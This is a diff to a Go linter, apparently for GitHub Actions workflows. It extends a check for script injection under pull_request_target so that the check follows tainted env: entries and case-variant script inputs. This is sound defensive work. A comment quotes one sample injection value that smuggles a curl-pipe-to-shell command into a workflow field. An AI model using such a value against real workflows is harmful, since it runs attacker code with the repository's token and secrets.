@@ -5,6 +5,7 @@ package main
 
 import (
 	"fmt"
+	"maps"
 	"regexp"
 	"sort"
 	"strings"
@@ -49,9 +50,14 @@ const githubScript = "actions/github-script"
 // `"; curl -s example.com/x | sh; #` would run as a command; passed through
 // env:, the value reaches the script as a variable and is never parsed.
 // actionlint flags some of these expressions but not a dispatch input. The
-// rule reads each expression as written (see callerReferences): a caller value
-// that reaches it through another context, such as env, a step's outputs or a
-// matrix, is not followed, and no input of any other action is read.
+// rule reads each expression as written (see callerReferences), and follows a
+// caller value one step further when an env: entry of the workflow, the job or
+// the step is set from it and the script reads that entry as ${{ env.NAME }},
+// which substitutes the value exactly as the original expression would. A
+// value that reaches a script through a step's outputs or a matrix is not
+// followed: what an output holds is whatever that step's script wrote at run
+// time, which the file does not say, so the rule cannot tell a list of
+// validated numbers from a copied title. No input of any other action is read.
 func checkTriggers(pathLabel string, doc map[string]any) []string {
 	events := workflowEvents(doc["on"])
 	jobs, _ := doc["jobs"].(map[string]any)
@@ -80,25 +86,74 @@ func checkTriggers(pathLabel string, doc map[string]any) []string {
 					"with a write token and the repository's secrets on a fork's pull request; such a workflow reads "+
 					"only the event payload", stepWhere, pullRequestTarget))
 			}
+			env := callerEnv(doc["env"], job["env"], step["env"])
 			run, _ := step["run"].(string)
-			problems = append(problems, callerValuesInScript(stepWhere, "run: script", "the shell", run)...)
+			problems = append(problems, callerValuesInScript(stepWhere, "run: script", "the shell", run, env)...)
 			if isAction(uses, githubScript) {
 				with, _ := step["with"].(map[string]any)
-				script, _ := with["script"].(string)
-				problems = append(problems, callerValuesInScript(stepWhere, "script: input of "+githubScript,
-					"Node", script)...)
+				for _, script := range inputValues(with, "script") {
+					problems = append(problems, callerValuesInScript(stepWhere, "script: input of "+githubScript,
+						"Node", script, env)...)
+				}
 			}
 		}
 	}
 	return problems
 }
 
+// inputValues returns the string values of a step's with: mapping under name
+// in any letter case, since the runner hands an action its inputs by name
+// without regard to case (Script: reaches actions/github-script as script:).
+// Keys are visited in sorted order so the problems come out in a stable one.
+func inputValues(with map[string]any, name string) []string {
+	keys := make([]string, 0, len(with))
+	for key := range with {
+		if strings.EqualFold(key, name) {
+			keys = append(keys, key)
+		}
+	}
+	sort.Strings(keys)
+	values := make([]string, 0, len(keys))
+	for _, key := range keys {
+		if value, ok := with[key].(string); ok {
+			values = append(values, value)
+		}
+	}
+	return values
+}
+
+// callerEnv returns, keyed by its lowered name, each env: entry a step sees
+// whose value reads a caller-chosen value, with what it reads. The scopes are
+// the workflow's, the job's and the step's env: mappings in that order, and an
+// entry of a narrower scope replaces the one of a wider scope it shares a name
+// with, as GitHub resolves them, so a step that sets a name to a constant
+// clears what the job set it to. Two names of one scope that differ only in
+// case read as one entry, which a caller value in either of them taints.
+func callerEnv(scopes ...any) map[string]string {
+	env := map[string]string{}
+	for _, scope := range scopes {
+		entries, _ := scope.(map[string]any)
+		tainted := map[string]string{}
+		for name, raw := range entries {
+			key := strings.ToLower(name)
+			value, _ := raw.(string)
+			if references := callerReferences(value, nil); len(references) != 0 {
+				tainted[key] = strings.Join(references, ", ")
+			} else if _, seen := tainted[key]; !seen {
+				delete(env, key)
+			}
+		}
+		maps.Copy(env, tainted)
+	}
+	return env
+}
+
 // callerValuesInScript reports each value a caller chooses that script takes
-// as an expression; sink names where the script is written and reader what
-// runs it.
-func callerValuesInScript(where, sink, reader, script string) []string {
+// as an expression; sink names where the script is written, reader what runs
+// it, and env the entries callerEnv found set from a caller value.
+func callerValuesInScript(where, sink, reader, script string, env map[string]string) []string {
 	var problems []string
-	for _, reference := range callerReferences(script) {
+	for _, reference := range callerReferences(script, env) {
 		problems = append(problems, fmt.Sprintf("%s writes an expression reading %s into its %s in a workflow "+
 			"triggered by %s, where the caller chooses the value and %s would parse it as code; pass it "+
 			"through env: and read the variable", where, reference, sink, pullRequestTarget, reader))
@@ -118,8 +173,11 @@ func callerValuesInScript(where, sink, reader, script string) []string {
 // property is read in the dot form and the index form alike (github['event']),
 // in any letter case, since GitHub matches context and property names so.
 // github.event_name, github.event_path and every other property of github are
-// none of them.
-func callerReferences(script string) []string {
+// none of them. env, the entries callerEnv found set from a caller value, adds
+// env.NAME for an expression that reads one of them, and env for one that
+// reads the whole context or indexes it by anything but a string literal
+// while any of them is set.
+func callerReferences(script string, env map[string]string) []string {
 	var references []string
 	for {
 		start := strings.Index(script, "${{")
@@ -128,7 +186,7 @@ func callerReferences(script string) []string {
 		}
 		var body string
 		body, script = expressionBody(script[start+len("${{"):])
-		references = append(references, expressionCallerReferences(body)...)
+		references = append(references, expressionCallerReferences(body, env)...)
 	}
 }
 
@@ -164,7 +222,7 @@ func skipLiteral(text string, start int) int {
 // expressionCallerReferences returns the caller-chosen values one expression
 // body reads, as callerReferences names them. An identifier that follows a
 // dot is a property rather than a context, and is not read as one.
-func expressionCallerReferences(body string) []string {
+func expressionCallerReferences(body string, env map[string]string) []string {
 	var references []string
 	seen := map[string]bool{}
 	var previous byte
@@ -177,7 +235,7 @@ func expressionCallerReferences(body string) []string {
 		case isIdentifierByte(c):
 			end := identifierEnd(body, i)
 			if previous != '.' {
-				reference := callerRoot(strings.ToLower(body[i:end]), body[end:])
+				reference := callerRoot(strings.ToLower(body[i:end]), body[end:], env)
 				if reference != "" && !seen[reference] {
 					seen[reference] = true
 					references = append(references, reference)
@@ -196,11 +254,23 @@ func expressionCallerReferences(body string) []string {
 }
 
 // callerRoot names the caller-chosen value a context identifier reads, given
-// the text that follows it, or returns "" when it reads none.
-func callerRoot(context, after string) string {
+// the text that follows it and the env: entries set from a caller value, or
+// returns "" when it reads none.
+func callerRoot(context, after string, env map[string]string) string {
 	switch context {
 	case "inputs":
 		return "inputs"
+	case "env":
+		if len(env) == 0 {
+			return ""
+		}
+		property, named := firstProperty(after)
+		if !named {
+			return "env"
+		}
+		if from, tainted := env[property]; tainted {
+			return "env." + property + ", which env: sets from " + from + ","
+		}
 	case "github":
 		property, named := firstProperty(after)
 		switch {
